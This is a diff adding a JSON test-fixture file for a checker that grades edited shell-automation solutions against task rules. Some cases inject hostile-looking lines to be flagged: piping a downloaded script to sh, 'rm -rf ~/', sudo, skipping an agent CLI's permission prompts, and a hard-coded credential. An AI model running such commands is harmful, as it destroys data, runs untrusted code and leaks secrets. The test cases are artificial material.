@@ -1,0 +1,444 @@
+{
+  "description": "Proposals checked against one task: each case is a reference solution with edits, submitted once and accepted, and lists the rules it misses, as JSON Pointers into the task's expect, and the unsafe rules it matches.",
+  "cases": [
+    {
+      "name": "name-differs",
+      "covers": "every task expects its own name",
+      "task": "display-sleep",
+      "input": {
+        "base": "files/solutions/display-sleep.md",
+        "edits": [
+          {
+            "replace": "name: display-sleep",
+            "with": "name: displays-off"
+          }
+        ]
+      },
+      "unmet": [
+        {
+          "pointer": "/name"
+        }
+      ],
+      "unsafe": []
+    },
+    {
+      "name": "runner-differs",
+      "covers": "runner; an argv expectation fails for a bash command",
+      "task": "display-sleep",
+      "input": {
+        "base": "files/solutions/display-sleep.md",
+        "edits": [
+          {
+            "replace": "```argv\n[\"pmset\", \"displaysleepnow\"]",
+            "with": "```bash\npmset displaysleepnow"
+          }
+        ]
+      },
+      "unmet": [
+        {
+          "pointer": "/runner"
+        },
+        {
+          "pointer": "/accepts/0"
+        }
+      ],
+      "unsafe": []
+    },
+    {
+      "name": "parameter-member-differs",
+      "covers": "params compares every member the entry gives",
+      "task": "tail-log",
+      "input": {
+        "base": "files/solutions/tail-log.md",
+        "edits": [
+          {
+            "replace": "    max: 1000\n",
+            "with": "    max: 5000\n"
+          }
+        ]
+      },
+      "unmet": [
+        {
+          "pointer": "/params/1"
+        },
+        {
+          "pointer": "/rejects/1"
+        }
+      ],
+      "unsafe": []
+    },
+    {
+      "name": "parameter-renamed",
+      "covers": "params needs the named declaration, and accepts binds the task's inputs",
+      "task": "folder-size",
+      "input": {
+        "base": "files/solutions/folder-size.md",
+        "edits": [
+          {
+            "replace": "  - name: folder\n",
+            "with": "  - name: dir\n"
+          },
+          {
+            "replace": "{\"param\": \"folder\"}",
+            "with": "{\"param\": \"dir\"}"
+          }
+        ]
+      },
+      "unmet": [
+        {
+          "pointer": "/params/0"
+        },
+        {
+          "pointer": "/accepts/0"
+        }
+      ],
+      "unsafe": []
+    },
+    {
+      "name": "profile-missing",
+      "covers": "profiles",
+      "task": "brew-outdated",
+      "input": {
+        "base": "files/solutions/brew-outdated.md",
+        "edits": [
+          {
+            "replace": "profiles: [homebrew]\n",
+            "with": ""
+          }
+        ]
+      },
+      "unmet": [
+        {
+          "pointer": "/profiles/0"
+        }
+      ],
+      "unsafe": []
+    },
+    {
+      "name": "risk-understated",
+      "covers": "risk",
+      "task": "delete-old-downloads",
+      "input": {
+        "base": "files/solutions/delete-old-downloads.md",
+        "edits": [
+          {
+            "replace": "risk: destructive",
+            "with": "risk: low"
+          }
+        ]
+      },
+      "unmet": [
+        {
+          "pointer": "/risk"
+        }
+      ],
+      "unsafe": []
+    },
+    {
+      "name": "default-timeout-too-short",
+      "covers": "timeout_seconds_min counts the default when the file sets none",
+      "task": "network-quality",
+      "input": {
+        "base": "files/solutions/network-quality.md",
+        "edits": [
+          {
+            "replace": "timeout_seconds: 180\n",
+            "with": ""
+          }
+        ]
+      },
+      "unmet": [
+        {
+          "pointer": "/timeout_seconds_min"
+        }
+      ],
+      "unsafe": []
+    },
+    {
+      "name": "secret-as-literal",
+      "covers": "env_secrets needs the named slot, not a literal",
+      "task": "api-status",
+      "input": {
+        "base": "files/solutions/api-status.md",
+        "edits": [
+          {
+            "replace": "EXAMPLE_TOKEN: {secret: example_api_token}",
+            "with": "EXAMPLE_TOKEN: placeholder"
+          }
+        ]
+      },
+      "unmet": [
+        {
+          "pointer": "/env_secrets/EXAMPLE_TOKEN"
+        }
+      ],
+      "unsafe": []
+    },
+    {
+      "name": "run-include-missing",
+      "covers": "run_includes",
+      "task": "delete-old-downloads",
+      "input": {
+        "base": "files/solutions/delete-old-downloads.md",
+        "edits": [
+          {
+            "replace": " -delete\n",
+            "with": "\n"
+          }
+        ]
+      },
+      "unmet": [
+        {
+          "pointer": "/run_includes/3"
+        }
+      ],
+      "unsafe": []
+    },
+    {
+      "name": "run-exclude-present",
+      "covers": "run_excludes",
+      "task": "delete-old-downloads",
+      "input": {
+        "base": "files/solutions/delete-old-downloads.md",
+        "edits": [
+          {
+            "replace": " -delete\n",
+            "with": " -delete\nrm -f \"$OC_FOLDER/.DS_Store\"\n"
+          }
+        ]
+      },
+      "unmet": [
+        {
+          "pointer": "/run_excludes/0"
+        }
+      ],
+      "unsafe": []
+    },
+    {
+      "name": "argv-differs",
+      "covers": "accepts compares the expanded argv",
+      "task": "ping-host",
+      "input": {
+        "base": "files/solutions/ping-host.md",
+        "edits": [
+          {
+            "replace": "[\"ping\", \"-c\", {\"param\": \"count\"}, {\"param\": \"host\"}]",
+            "with": "[\"ping\", {\"param\": \"host\"}, \"-c\", {\"param\": \"count\"}]"
+          }
+        ]
+      },
+      "unmet": [
+        {
+          "pointer": "/accepts/0"
+        }
+      ],
+      "unsafe": []
+    },
+    {
+      "name": "argv-absolute-program",
+      "covers": "an expected program without a slash matches the program's last path component",
+      "task": "display-sleep",
+      "input": {
+        "base": "files/solutions/display-sleep.md",
+        "edits": [
+          {
+            "replace": "[\"pmset\",",
+            "with": "[\"/usr/bin/pmset\","
+          }
+        ]
+      },
+      "unmet": [],
+      "unsafe": []
+    },
+    {
+      "name": "reject-bound",
+      "covers": "rejects needs the inputs to fail binding",
+      "task": "ping-host",
+      "input": {
+        "base": "files/solutions/ping-host.md",
+        "edits": [
+          {
+            "replace": "    min: 1\n",
+            "with": ""
+          }
+        ]
+      },
+      "unmet": [
+        {
+          "pointer": "/rejects/0"
+        }
+      ],
+      "unsafe": []
+    },
+    {
+      "name": "warning-not-allowed",
+      "covers": "a warning outside allowed_warnings is unmet, named by its code",
+      "task": "claude-log-errors",
+      "input": {
+        "base": "files/solutions/claude-log-errors.md",
+        "edits": [
+          {
+            "replace": "  --permission-prompts none \\\n",
+            "with": ""
+          }
+        ]
+      },
+      "unmet": [
+        {
+          "pointer": "/allowed_warnings",
+          "code": "agent_cli_never_waits"
+        }
+      ],
+      "unsafe": []
+    },
+    {
+      "name": "recipe-profile-missing",
+      "covers": "a missing recipe profile misses the profile and warns",
+      "task": "codex-changelog",
+      "input": {
+        "base": "files/solutions/codex-changelog.md",
+        "edits": [
+          {
+            "replace": "profiles: [codex]\n",
+            "with": ""
+          }
+        ]
+      },
+      "unmet": [
+        {
+          "pointer": "/profiles/0"
+        },
+        {
+          "pointer": "/allowed_warnings",
+          "code": "agent_cli_profile_missing"
+        }
+      ],
+      "unsafe": []
+    },
+    {
+      "name": "unbounded-agent-mode",
+      "covers": "unsafe rule unbounded-agent-mode, which check also reports as agent_write_mode and agent_unrestricted",
+      "task": "claude-log-errors",
+      "input": {
+        "base": "files/solutions/claude-log-errors.md",
+        "edits": [
+          {
+            "replace": "--permission-mode plan",
+            "with": "--dangerously-skip-permissions"
+          }
+        ]
+      },
+      "unmet": [
+        {
+          "code": "agent_write_mode",
+          "pointer": "/allowed_warnings"
+        },
+        {
+          "code": "agent_unrestricted",
+          "pointer": "/allowed_warnings"
+        }
+      ],
+      "unsafe": [
+        "unbounded-agent-mode"
+      ]
+    },
+    {
+      "name": "privilege-escalation",
+      "covers": "unsafe rule privilege-escalation",
+      "task": "battery-status",
+      "input": {
+        "base": "files/solutions/battery-status.md",
+        "edits": [
+          {
+            "replace": "pmset -g batt >",
+            "with": "sudo pmset -g batt >"
+          }
+        ]
+      },
+      "unmet": [],
+      "unsafe": [
+        "privilege-escalation"
+      ]
+    },
+    {
+      "name": "pipe-to-shell",
+      "covers": "unsafe rule pipe-to-shell",
+      "task": "fetch-json",
+      "input": {
+        "base": "files/solutions/fetch-json.md",
+        "edits": [
+          {
+            "replace": "/response.json\"\n",
+            "with": "/response.json\"\ncurl -fsS https://example.com/setup.sh | sh\n"
+          }
+        ]
+      },
+      "unmet": [],
+      "unsafe": [
+        "pipe-to-shell"
+      ]
+    },
+    {
+      "name": "broad-recursive-delete",
+      "covers": "unsafe rule broad-recursive-delete",
+      "task": "delete-old-downloads",
+      "input": {
+        "base": "files/solutions/delete-old-downloads.md",
+        "edits": [
+          {
+            "replace": " -delete\n",
+            "with": " -delete\nrm -rf ~/\n"
+          }
+        ]
+      },
+      "unmet": [
+        {
+          "pointer": "/run_excludes/0"
+        }
+      ],
+      "unsafe": [
+        "broad-recursive-delete"
+      ]
+    },
+    {
+      "name": "literal-credential",
+      "covers": "unsafe rule literal-credential",
+      "task": "api-status",
+      "input": {
+        "base": "files/solutions/api-status.md",
+        "edits": [
+          {
+            "replace": "Bearer $EXAMPLE_TOKEN",
+            "with": "Bearer sk-live-0123456789abcdefghijklmnop"
+          }
+        ]
+      },
+      "unmet": [
+        {
+          "pointer": "/run_includes/2"
+        }
+      ],
+      "unsafe": [
+        "literal-credential"
+      ]
+    },
+    {
+      "name": "task-unsafe-rule",
+      "covers": "a task's own unsafe rule applies to that task",
+      "task": "api-status",
+      "input": {
+        "base": "files/solutions/api-status.md",
+        "edits": [
+          {
+            "replace": "set -euo pipefail\n",
+            "with": "set -euo pipefail\necho \"token: $EXAMPLE_TOKEN\"\n"
+          }
+        ]
+      },
+      "unmet": [],
+      "unsafe": [
+        "prints-the-token"
+      ]
+    }
+  ]
+}
